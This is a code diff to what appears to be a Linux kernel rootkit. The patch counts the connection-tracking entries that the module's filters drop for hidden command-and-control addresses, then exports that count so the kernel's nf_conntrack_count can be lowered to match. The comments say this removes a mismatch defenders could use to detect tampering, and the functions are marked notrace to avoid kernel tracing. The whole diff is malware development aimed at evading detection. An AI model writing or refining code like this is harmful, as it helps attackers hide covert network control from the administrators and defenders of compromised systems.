@@ -42,6 +42,20 @@ static inline bool is_hidden_ipv4(__be32 addr) {
     return (addr == cached_ipv4);
 }
 
+/* nf_conntrack_count reconciliation (critic finding): the ctnetlink and
+ * /proc/net/nf_conntrack filters drop the C2 flows, but the global
+ * counter keeps counting them — `count` exceeding the visible table is
+ * a direct tamper oracle. filter_conntrack_messages records how many
+ * entries the last dump removed; the sysctl read handler subtracts the
+ * same delta. Snapshot semantics: each full dump overwrites the count. */
+static atomic_t nch_ct_hidden = ATOMIC_INIT(0);
+
+notrace int nch_conntrack_hidden_delta(void)
+{
+    return atomic_read(&nch_ct_hidden);
+}
+EXPORT_SYMBOL(nch_conntrack_hidden_delta);
+
 static inline bool is_hidden_ipv6(const struct in6_addr *addr) {
     return ipv6_addr_equal(addr, &ipv6_ip_);
 }
@@ -448,6 +462,7 @@ notrace long filter_conntrack_messages(unsigned char *buf, long len)
     unsigned char *out_pos = buf;
     long remaining = len;
     long new_len = 0;
+    long hidden_count = 0;
     bool any_filtered = false;
     unsigned char *ip_bytes = (unsigned char *)&cached_ipv4;
     
@@ -506,11 +521,18 @@ notrace long filter_conntrack_messages(unsigned char *buf, long len)
                 memmove(out_pos, pos, NLMSG_ALIGN(nlh->nlmsg_len));
             out_pos += NLMSG_ALIGN(nlh->nlmsg_len);
             new_len += NLMSG_ALIGN(nlh->nlmsg_len);
+        } else {
+            hidden_count++;
         }
         
         pos += NLMSG_ALIGN(nlh->nlmsg_len);
         remaining -= NLMSG_ALIGN(nlh->nlmsg_len);
     }
+    
+    /* nf_conntrack_count reconciliation: publish how many entries the
+     * last full dump removed so the sysctl read handler can subtract
+     * the same delta (see clear_taint_dmesg.c rewrite_conntrack_count). */
+    atomic_set(&nch_ct_hidden, (int)hidden_count);
     
     if (any_filtered && new_len == 0) {
         struct nlmsghdr *done_msg = (struct nlmsghdr *)buf;
